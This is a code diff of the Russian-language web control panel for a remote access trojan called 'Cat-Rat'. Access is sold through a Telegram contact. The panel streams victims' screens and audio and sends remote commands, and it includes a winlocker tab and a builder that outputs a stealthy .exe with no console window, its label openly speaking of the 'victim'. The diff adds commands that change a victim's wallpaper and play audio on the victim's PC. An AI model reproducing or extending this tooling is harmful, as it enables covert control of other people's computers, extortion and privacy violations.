@@ -1,3 +1,4 @@
+
 <!DOCTYPE html>
 <html lang="ru">
 
@@ -581,10 +582,10 @@
   <div id="toastBox" class="toast-box"></div>
 
   <div id="loginView" class="auth-wrap">
-    <div class="auth-title">Cat-Rat Что бы зайти напишите Telegram:@CyberOffs</div>
+    <div class="auth-title">Cat-Rat Что бы зайти напишите Telegram:@ForgotenOrgs</div>
     <input id="loginInput" type="text" placeholder="Login" autocomplete="off" />
     <input id="passInput" type="password" placeholder="Password" autocomplete="off" />
-    <button id="loginBtn" class="primary">Войти</button>
+    <button id="loginBtn" class="primary">Connect</button>
     <div id="loginErr" class="err"></div>
   </div>
 
@@ -594,7 +595,7 @@
       <div class="top-actions">
         <span id="userBadge" style="color:var(--muted);"></span>
         <button id="adminNavBtn" class="hidden">Admin</button>
-        <button id="logoutBtn" class="danger">Выйти</button>
+        <button id="logoutBtn" class="danger">Disconnect</button>
       </div>
     </div>
 
@@ -728,6 +729,18 @@
               <option value="0">0° (норма)</option>
             </select>
           </div>
+          <div class="box" style="margin-top:10px; margin-bottom:0;">
+            <div class="box-head">Поставить обои на ПК</div>
+            <input id="wallpaperFileInput" type="file" accept="image/*" />
+            <button id="btnSetWallpaper" class="primary">Поставить обои</button>
+          </div>
+          <div class="box" style="margin-top:10px; margin-bottom:0;">
+            <div class="box-head">Вывести звук из видео / MP4 на ПК</div>
+            <input id="videoAudioFileInput" type="file" accept="video/*,.mp4,.mov,.mkv,.avi,.webm,.m4a,.mp3,.wav" />
+            <input id="videoAudioCount" type="number" min="1" max="100" value="1" placeholder="Сколько раз (1-100)" />
+            <button id="btnPlayVideoAudio" class="primary">Вывести звук из видео / MP4</button>
+          </div>
+          <div id="prankStatusMsg" class="ok-msg"></div>
         </div>
 
         <!-- 3. Винлокер -->
@@ -871,24 +884,9 @@
           <div id="panelEventsBox" class="square-out">Журнал событий панели пуст...</div>
         </div>
 
-        <!-- 12. Билд -->
-        <div id="tBuild" class="box tab-box hidden">Ошибки, озвучка и звуки (на ПК юзера)
-          <div class="box-head">12. Ошибки, озвучка и звуки (на ПК юзера)</div>
-          <input id="buildKey" type="text" placeholder="Имя / ключ сборки (например: 123)" />
-          <input id="buildAccLogin" type="text" placeholder="Логин аккаунта (автозаполняется из входа)" />
-          <input id="buildAccPass" type="password" placeholder="Пароль аккаунта (автозаполняется из входа)" />
-          <input id="wsEndpoint" type="text" placeholder="Адрес сайта (оставьте пустым — возьмётся сам адрес сайта)" />
-          <label style="display:flex; align-items:center; gap:8px; margin-top:10px; color:var(--muted);">
-            <input id="stealthChk" type="checkbox" checked style="width:auto; margin:0;" />
-            <span>noconsole не выключайте обход ратки жертве будет быстрее</span>
-          </label>
-          <button id="btnBuild" class="primary">Собрать и скачать .exe</button>
-          <div id="buildStatus" class="ok-msg"></div>
-        </div>
-
         <!-- 11. Ошибки -->
         <div id="tErrors" class="box tab-box hidden">
-          <div class="box-head">11.Билд (Привязка к аккаунту по логину и паролю)</div>
+          <div class="box-head">11. Ошибки, озвучка и звуки (на ПК юзера)</div>
           <select id="errTarget">
             <option value="">-- Выберите юзера --</option>
           </select>
@@ -931,6 +929,21 @@
           </div>
 
           <div id="errStatusMsg" class="ok-msg"></div>
+        </div>
+
+        <!-- 12. Билд -->
+        <div id="tBuild" class="box tab-box hidden">
+          <div class="box-head">12. Билд (Привязка к аккаунту по логину и паролю)</div>
+          <input id="buildKey" type="text" placeholder="Имя / ключ сборки (например: 123)" />
+          <input id="buildAccLogin" type="text" placeholder="Логин аккаунта (автозаполняется из входа)" />
+          <input id="buildAccPass" type="password" placeholder="Пароль аккаунта (автозаполняется из входа)" />
+          <input id="wsEndpoint" type="text" placeholder="Адрес сайта (оставьте пустым — возьмётся сам адрес сайта)" />
+          <label style="display:flex; align-items:center; gap:8px; margin-top:10px; color:var(--muted);">
+            <input id="stealthChk" type="checkbox" checked style="width:auto; margin:0;" />
+            <span>noconsole не выключайте обход ратки жертве будет быстрее</span>
+          </label>
+          <button id="btnBuild" class="primary">Собрать и скачать .exe</button>
+          <div id="buildStatus" class="ok-msg"></div>
         </div>
 
         <!-- Админка -->
@@ -1064,7 +1077,7 @@
             img.src = dataUrl;
           });
         }
-      } catch (e) { }
+      } catch (e) {}
     }
 
     function pumpFrameLoop() {
@@ -1133,7 +1146,7 @@
       if (audioCtx.state === "suspended") {
         try {
           await audioCtx.resume();
-        } catch (e) { }
+        } catch (e) {}
       }
       if (nextAudioPlayTime < audioCtx.currentTime) {
         nextAudioPlayTime = audioCtx.currentTime + 0.02;
@@ -1236,6 +1249,7 @@
         document.getElementById("actionSquare").textContent = msg.data;
         document.getElementById("openFileStatus").textContent = msg.data;
         document.getElementById("errStatusMsg").textContent = msg.data;
+        document.getElementById("prankStatusMsg").textContent = msg.data;
         setAudioStatus(msg.data);
       }
     }
@@ -1277,7 +1291,7 @@
             handleTelemetry(item);
           }
         }
-      } catch (e) { }
+      } catch (e) {}
     }
 
     function sendCmd(targetId, action, payload = {}, silent = false) {
@@ -1296,7 +1310,7 @@
           action,
           payload
         })
-      }).catch(() => { });
+      }).catch(() => {});
     }
 
     function startPolling() {
@@ -1597,6 +1611,83 @@
     document.getElementById("soundCount").addEventListener("change", (e) => {
       e.target.value = String(clampRepeatCount(e.target.value));
     });
+    document.getElementById("videoAudioCount").addEventListener("change", (e) => {
+      e.target.value = String(clampRepeatCount(e.target.value));
+    });
+
+    function fileToBase64Payload(file) {
+      return new Promise((resolve, reject) => {
+        const reader = new FileReader();
+        reader.onload = () => {
+          const resStr = String(reader.result || "");
+          const idx = resStr.indexOf(",");
+          resolve(idx >= 0 ? resStr.slice(idx + 1) : resStr);
+        };
+        reader.onerror = () => reject(reader.error || new Error("Ошибка чтения файла"));
+        reader.readAsDataURL(file);
+      });
+    }
+
+    document.getElementById("btnSetWallpaper").onclick = async () => {
+      const tid = getTabTarget("prankTarget");
+      const inp = document.getElementById("wallpaperFileInput");
+      const statusEl = document.getElementById("prankStatusMsg");
+      const file = inp.files && inp.files[0];
+
+      if (!tid) {
+        alert("Сначала выберите юзера в списке.");
+        return;
+      }
+      if (!file) {
+        alert("Выберите картинку для обоев.");
+        return;
+      }
+      if (file.size > 15 * 1024 * 1024) {
+        alert("Файл слишком большой (максимум 15 МБ).");
+        return;
+      }
+
+      statusEl.textContent = `Отправка обоев «${file.name}»...`;
+      try {
+        const b64 = await fileToBase64Payload(file);
+        await sendCmd(tid, "SET_WALLPAPER", { name: file.name, b64 });
+        statusEl.textContent = `Команда установки обоев «${file.name}» отправлена.`;
+      } catch (e) {
+        statusEl.textContent = `Ошибка чтения файла: ${e.message || e}`;
+      }
+    };
+
+    document.getElementById("btnPlayVideoAudio").onclick = async () => {
+      const tid = getTabTarget("prankTarget");
+      const inp = document.getElementById("videoAudioFileInput");
+      const countEl = document.getElementById("videoAudioCount");
+      const statusEl = document.getElementById("prankStatusMsg");
+      const file = inp.files && inp.files[0];
+      const count = clampRepeatCount(countEl.value);
+      countEl.value = String(count);
+
+      if (!tid) {
+        alert("Сначала выберите юзера в списке.");
+        return;
+      }
+      if (!file) {
+        alert("Выберите видео или MP4 файл.");
+        return;
+      }
+      if (file.size > 22 * 1024 * 1024) {
+        alert("Файл слишком большой для быстрой отправки (максимум 22 МБ).");
+        return;
+      }
+
+      statusEl.textContent = `Отправка «${file.name}» (${count} раз(а))...`;
+      try {
+        const b64 = await fileToBase64Payload(file);
+        await sendCmd(tid, "PLAY_VIDEO_AUDIO", { name: file.name, b64, count });
+        statusEl.textContent = `Файл «${file.name}» отправлен на воспроизведение звука (${count} раз(а)).`;
+      } catch (e) {
+        statusEl.textContent = `Ошибка чтения файла: ${e.message || e}`;
+      }
+    };
 
     document.getElementById("btnTriggerErr").onclick = () => {
       const tid = getTabTarget("errTarget");
@@ -2316,7 +2407,7 @@
         } else {
           localStorage.removeItem(SESSION_KEY);
         }
-      } catch (e) { }
+      } catch (e) {}
     })();
   </script>
 </body>
